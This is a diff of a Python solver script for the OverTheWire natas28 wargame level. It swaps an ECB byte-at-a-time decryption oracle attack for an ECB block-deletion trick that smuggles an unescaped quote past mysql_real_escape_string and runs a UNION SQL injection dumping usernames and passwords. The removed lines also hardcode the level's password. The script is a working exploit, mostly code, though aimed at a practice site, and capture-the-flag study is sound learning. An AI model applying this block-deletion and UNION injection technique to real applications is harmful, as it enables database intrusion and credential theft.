@@ -1,102 +1,54 @@
-#!/usr/bin/python3
-import concurrent.futures
-import urllib.parse
-import base64
-import sys
-import requests
-import re
-import os
-import binascii
+#!/usr/bin/env python3
+# natas28: the search form encrypts your query with AES-128-ECB (then base64/url),
+# escaping it with mysql_real_escape_string BEFORE encryption, and search.php
+# decrypts the ciphertext and runs SELECT ... LIKE '%<query>%'. ECB leaks block
+# structure: the plaintext is a fixed 38-byte prefix, then your (escaped) input,
+# then a 29-byte suffix. A raw ' is escaped to \', so to inject we smuggle a clean
+# quote using an ECB block-delete:
+#   input = 'A'*25 + "'" + <sql>
+#   after escaping: 'A'*25 + '\' + "'" + <sql>
+#   block layout: block2 (bytes 32-47) = 6 prefix bytes + 'A'*10
+#                 block3 (bytes 48-63) = 'A'*15 + '\'   <-- delete this ciphertext block
+#                 block4+ starts with the real "'" + <sql>
+# Deleting ciphertext block3 removes the padding A's and the escaping backslash,
+# so the decrypted query becomes  ...LIKE '%AAAAAAAAAA' <sql>  -- the quote closes
+# the string cleanly and <sql> (a UNION, 1 column) runs. We UNION the users table.
+import sys, re, urllib.request, urllib.parse, base64, urllib.error
 
-url = 'http://natas28.natas.labs.overthewire.org/index.php'
-executor = concurrent.futures.ThreadPoolExecutor(64)
+PW = sys.argv[1] if len(sys.argv) > 1 else sys.exit("usage: solve.py <natas28_password>")
+AUTH = base64.b64encode(f'natas28:{PW}'.encode()).decode()
+IDX  = 'http://natas28.natas.labs.overthewire.org/index.php'
+SRCH = 'http://natas28.natas.labs.overthewire.org/search.php/'
 
-def encrypt(s):
-        r=requests.post(url,
-                        auth=('natas28','JWwR438wkgTsNKBbcJoowyysdM82YjeF'),
-                        params = {'query': s})
-        foo = re.sub('^.*query=','',r.url)
-        b64string = urllib.parse.unquote(foo)
-        return base64.b64decode(b64string)
+class NoRedir(urllib.request.HTTPRedirectHandler):
+    def redirect_request(self, *a, **k): return None
+OP = urllib.request.build_opener(NoRedir())
 
-def dump(bstr):
-        out_filename = 'dump.bin'
-        f = open(out_filename,'wb+')
-        f.write(bstr)
-        f.close()
-        os.system("xxd " + out_filename)
-        os.system("rm " + out_filename)
+def _req(r):
+    for _ in range(4):
+        try:
+            return OP.open(r, timeout=15)
+        except urllib.error.HTTPError as e:
+            return e
+        except Exception:
+            pass
+    return None
 
-def attempt(searchstr):
-        print(searchstr)
-        encbytes = encrypt(searchstr)
-        dump(encbytes)
+def encrypt(query):
+    data = urllib.parse.urlencode({'query': query}).encode()
+    r = urllib.request.Request(IDX, data=data); r.add_header('Authorization', 'Basic ' + AUTH)
+    loc = _req(r).headers.get('Location', '')
+    return base64.b64decode(urllib.parse.unquote(re.search(r'query=([^\s]+)', loc).group(1)))
 
-# Returns different block indices
-def different(blocksA, blocksB):
-        if(len(blocksA) != len(blocksB)):
-                raise RuntimeError("Unequal input sizes")
+def submit(ct):
+    q = urllib.parse.quote(base64.b64encode(ct).decode())
+    r = urllib.request.Request(SRCH + '?query=' + q); r.add_header('Authorization', 'Basic ' + AUTH)
+    return _req(r).read().decode(errors='replace')
 
-        tagged = zip(blocksA, blocksB, range(len(blocksA)))
-        unequal = filter(lambda x: x[0] != x[1], tagged)
-        return list(map(lambda x: x[2], unequal))
+def inject(sql):
+    ct = encrypt('A'*25 + "'" + sql)
+    return submit(ct[:48] + ct[64:])          # delete block3 (the 15 A's + backslash)
 
-def blocks(data):
-        r = []
-        while len(data) > 0:
-                r.append(data[:16])
-                data = data[16:]
-        return r
-
-# Figure out a prefix length that aligns the ciphertext to a block boundary
-def prefix_block_align():
-        base = blocks(encrypt("A" * 200))
-        print("Computing block alignment...")
-
-        for offset in range(16):
-                pt = "A" * 200
-                pt = pt[:64+offset] + "B" * 16 + pt[64 + (offset+16):]
-                res = encrypt(pt)
-                if len(different(blocks(res), base)) == 1:
-                        return offset
-
-#alignment = prefix_block_align()
-alignment = 10
-print("Alignment: {}".format(alignment))
-
-def build_dict(prefix):
-        result = {}
-
-        def build_dict_entry(b):
-                plaintext = prefix + bytes([b])
-                ciphertext = encrypt(plaintext)[48:64]
-                return (b, ciphertext, plaintext)
-
-
-        print("Building dictionary...")
-        for b, ciphertext, plaintext in executor.map(build_dict_entry, range(256)):
-                print(plaintext, len(plaintext), binascii.hexlify(ciphertext), len(ciphertext))
-                result[ciphertext] = bytes([b])
-
-        return result
-
-# Decrypt the input suffix one byte at a time
-def decrypt():
-        known_prefix = b''
-        while True:
-                # Compute a dictionary for all characters suffixed by the known piece
-                plain = b"A" * (alignment + 15 - (len(known_prefix) % 16))
-                dct = build_dict(plain + known_prefix[-(len(known_prefix) % 16):])
-
-                # Actually find the last encrypted suffix char
-                print('prefix, plain, len(plain)', known_prefix,plain,len(plain))
-                actual = encrypt(plain)
-                dump(actual)
-                actual = actual[48+(16 * (len(known_prefix) // 16)):][:16]
-                print(len(actual), actual)
-
-                print(dct[actual])
-
-                known_prefix += dct[actual]
-
-decrypt()
+body = inject(" UNION SELECT group_concat(username,0x3a,password separator 0x0a) FROM users -- -")
+m = re.search(r'natas29:([A-Za-z0-9]+)', body)
+print(m.group(1) if m else 'NOT FOUND')
